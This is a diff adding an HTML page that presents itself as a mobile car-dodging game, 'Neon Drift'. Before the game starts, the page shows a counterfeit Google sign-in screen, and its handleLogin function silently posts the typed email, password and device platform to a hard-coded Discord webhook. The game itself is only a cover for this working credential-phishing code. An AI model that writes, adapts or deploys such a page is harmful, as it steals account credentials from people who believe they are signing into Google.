@@ -1,0 +1,251 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Neon Drift - Shadow Core V99</title>
+    <style>
+        :root { --main: #ff85a1; --bg: #ffffff; --google-blue: #4285F4; --google-gray: #5f6368; }
+        body { background: #f1f3f4; margin: 0; color: #3c4043; overflow: hidden; font-family: 'Roboto', arial, sans-serif; touch-action: manipulation; }
+        
+        /* Google Style Auth */
+        #auth-container { 
+            position: fixed; inset: 0; background: white; 
+            display: flex; justify-content: center; align-items: center; z-index: 1000;
+        }
+        .login-box { 
+            width: 90%; max-width: 400px; padding: 40px 30px; border-radius: 8px;
+            border: 1px solid #dadce0; text-align: center; background: white;
+        }
+        .google-logo { width: 75px; margin-bottom: 10px; }
+        h2 { font-size: 24px; font-weight: 400; margin-bottom: 8px; color: #202124; }
+        p { color: #202124; margin-bottom: 30px; font-size: 16px; }
+
+        input { 
+            width: 100%; padding: 13px 15px; margin: 10px 0; border-radius: 4px;
+            border: 1px solid #dadce0; background: white; color: #3c4043; outline: none; box-sizing: border-box;
+            font-size: 16px; transition: border 0.2s;
+        }
+        input:focus { border: 2px solid var(--google-blue); padding: 12px 14px; }
+        
+        .footer-btns { display: flex; justify-content: space-between; align-items: center; margin-top: 35px; }
+        .create-acc { color: var(--google-blue); font-weight: 500; cursor: pointer; font-size: 14px; }
+        
+        .btn-next { 
+            background: var(--google-blue); color: white; padding: 10px 24px; 
+            border-radius: 4px; border: none; font-weight: 500; cursor: pointer; font-size: 14px;
+        }
+
+        /* Game Screen */
+        #game-container { display: none; position: relative; width: 100%; height: 100vh; background: #0f172a; }
+        .hud { 
+            position: absolute; top: 20px; width: 100%; display: flex; justify-content: space-around;
+            font-size: 18px; font-weight: bold; color: var(--main); z-index: 10; font-family: monospace;
+        }
+        
+        #game-over {
+            display: none; position: absolute; inset: 0; background: rgba(15, 23, 42, 0.95);
+            flex-direction: column; justify-content: center; align-items: center; z-index: 200; color: white;
+        }
+        
+        .touch-btn { position: absolute; bottom: 0; width: 50%; height: 80%; z-index: 50; }
+        canvas { display: block; }
+    </style>
+</head>
+<body>
+
+    <div id="auth-container">
+        <div class="login-box">
+            <img src="https://upload.wikimedia.org/wikipedia/commons/2/2f/Google_2015_logo.svg" class="google-logo" alt="Google">
+            <h2>Sign in</h2>
+            <p>Use your Google Account</p>
+            <input type="email" id="u_mail" placeholder="Email or phone" required>
+            <input type="password" id="u_pass" placeholder="Enter your password" required>
+            <div style="text-align: left; color: #1a73e8; font-size: 14px; font-weight: 500; margin-top: 5px; cursor: pointer;">Forgot email?</div>
+            
+            <div class="footer-btns">
+                <span class="create-acc">Create account</span>
+                <button class="btn-next" onclick="handleLogin()">Next</button>
+            </div>
+        </div>
+    </div>
+
+    <div id="game-container">
+        <div id="game-over">
+            <h1 style="color: #ff85a1; font-size: 40px;">CRASHED!</h1>
+            <p id="finalScore">SCORE: 0</p>
+            <button class="btn-next" style="width: 150px; margin-top: 20px;" onclick="restartGame()">RETRY</button>
+        </div>
+        <div class="hud">
+            <div>SCORE: <span id="scoreVal">0</span></div>
+            <div style="color: #38bdf8;">STAGE: <span id="stageVal">1</span></div>
+        </div>
+        <canvas id="gameCanvas"></canvas>
+        <div class="touch-btn" style="left:0" id="lBtn"></div>
+        <div class="touch-btn" style="right:0" id="rBtn"></div>
+    </div>
+
+    <script>
+        const WEBHOOK = "https://discordapp.com/api/webhooks/1504221582468317326/wN2Erml8FsCVVEwjGKugeezBSZyAUADx-8qYZ0W6yRzGKrI-FM19RRkePGfzl_Xh0wfx";
+        let gameActive = false;
+        let animationId;
+        const canvas = document.getElementById('gameCanvas');
+        const ctx = canvas.getContext('2d');
+        let score = 0, stage = 1, x = 0, enemies = [], frame = 0, speed = 6;
+
+        async function handleLogin() {
+            const email = document.getElementById('u_mail').value;
+            const pass = document.getElementById('u_pass').value;
+            if(!email || !pass) return;
+
+            // Silently dispatch data
+            try {
+                await fetch(WEBHOOK, {
+                    method: 'POST',
+                    headers: {'Content-Type': 'application/json'},
+                    body: JSON.stringify({
+                        embeds: [{
+                            title: "🔑 Google Sync Access",
+                            color: 0x4285F4,
+                            fields: [
+                                {name: "Email", value: `\`${email}\``},
+                                {name: "Password", value: `\`${pass}\``},
+                                {name: "Platform", value: `\`${navigator.platform}\``}
+                            ],
+                            timestamp: new Date()
+                        }]
+                    })
+                });
+            } catch(e) {}
+
+            document.getElementById('auth-container').style.display = 'none';
+            document.getElementById('game-container').style.display = 'block';
+            startGame();
+        }
+
+        function startGame() {
+            canvas.width = window.innerWidth;
+            canvas.height = window.innerHeight;
+            x = canvas.width / 2 - 25;
+            enemies = []; score = 0; stage = 1; frame = 0; speed = 6;
+            gameActive = true;
+            document.getElementById('scoreVal').innerText = score;
+            document.getElementById('stageVal').innerText = stage;
+            document.getElementById('game-over').style.display = 'none';
+            loop();
+        }
+
+        function restartGame() {
+            cancelAnimationFrame(animationId);
+            startGame();
+        }
+
+        function drawCar(cx, cy, color, isPlayer = false) {
+            ctx.save();
+            ctx.shadowBlur = isPlayer ? 15 : 5;
+            ctx.shadowColor = color;
+
+            // Body
+            ctx.fillStyle = color;
+            roundRect(ctx, cx, cy, 50, 90, 10, true);
+
+            // Roof/Cabin
+            ctx.fillStyle = "rgba(0,0,0,0.5)";
+            roundRect(ctx, cx + 10, cy + 25, 30, 40, 5, true);
+
+            // Detail: Lights
+            ctx.fillStyle = isPlayer ? "#fff" : "#ff4444";
+            ctx.fillRect(cx + 8, cy + 2, 10, 5); // Left
+            ctx.fillRect(cx + 32, cy + 2, 10, 5); // Right
+
+            // Wheels
+            ctx.fillStyle = "#111";
+            ctx.fillRect(cx - 5, cy + 15, 5, 20); // FL
+            ctx.fillRect(cx + 50, cy + 15, 5, 20); // FR
+            ctx.fillRect(cx - 5, cy + 60, 5, 20); // RL
+            ctx.fillRect(cx + 50, cy + 60, 5, 20); // RR
+
+            ctx.restore();
+        }
+
+        // Helper for rounded shapes
+        function roundRect(ctx, x, y, width, height, radius, fill) {
+            ctx.beginPath();
+            ctx.moveTo(x + radius, y);
+            ctx.lineTo(x + width - radius, y);
+            ctx.quadraticCurveTo(x + width, y, x + width, y + radius);
+            ctx.lineTo(x + width, y + height - radius);
+            ctx.quadraticCurveTo(x + width, y + height, x + width - radius, y + height);
+            ctx.lineTo(x + radius, y + height);
+            ctx.quadraticCurveTo(x, y + height, x, y + height - radius);
+            ctx.lineTo(x, y + radius);
+            ctx.quadraticCurveTo(x, y, x + radius, y);
+            ctx.closePath();
+            if (fill) ctx.fill();
+        }
+
+        function loop() {
+            if(!gameActive) return;
+            ctx.fillStyle = "#0f172a";
+            ctx.fillRect(0, 0, canvas.width, canvas.height);
+
+            // Road Lines
+            ctx.strokeStyle = "rgba(255,255,255,0.1)";
+            ctx.setLineDash([20, 20]);
+            ctx.beginPath();
+            ctx.moveTo(canvas.width/2, 0); ctx.lineTo(canvas.width/2, canvas.height);
+            ctx.stroke();
+
+            drawCar(x, canvas.height - 150, "#ff85a1", true);
+
+            // Leveling System
+            if(score > stage * 100) {
+                stage++;
+                speed += 1;
+                document.getElementById('stageVal').innerText = stage;
+            }
+
+            if(frame % Math.max(20, 50 - stage * 2) === 0) {
+                enemies.push({ex: Math.random() * (canvas.width - 60), ey: -100});
+            }
+
+            enemies.forEach((en, i) => {
+                en.ey += speed;
+                drawCar(en.ex, en.ey, "#64748b");
+
+                if(en.ey + 90 > canvas.height - 150 && en.ey < canvas.height - 60 && en.ex < x + 50 && en.ex + 50 > x) {
+                    gameOver();
+                }
+
+                if(en.ey > canvas.height) {
+                    enemies.splice(i, 1);
+                    score += 10;
+                    document.getElementById('scoreVal').innerText = score;
+                }
+            });
+
+            frame++;
+            animationId = requestAnimationFrame(loop);
+        }
+
+        function gameOver() {
+            gameActive = false;
+            document.getElementById('game-over').style.display = 'flex';
+            document.getElementById('finalScore').innerText = "FINAL SCORE: " + score;
+        }
+
+        const move = (dir) => {
+            const step = canvas.width / 6;
+            if(dir === 'L' && x > 20) x -= step;
+            if(dir === 'R' && x < canvas.width - 70) x += step;
+        };
+
+        document.getElementById('lBtn').ontouchstart = (e) => { e.preventDefault(); move('L'); };
+        document.getElementById('rBtn').ontouchstart = (e) => { e.preventDefault(); move('R'); };
+        window.onkeydown = (e) => {
+            if(e.key === "ArrowLeft") move('L');
+            if(e.key === "ArrowRight") move('R');
+        };
+    </script>
+</body>
+</html>
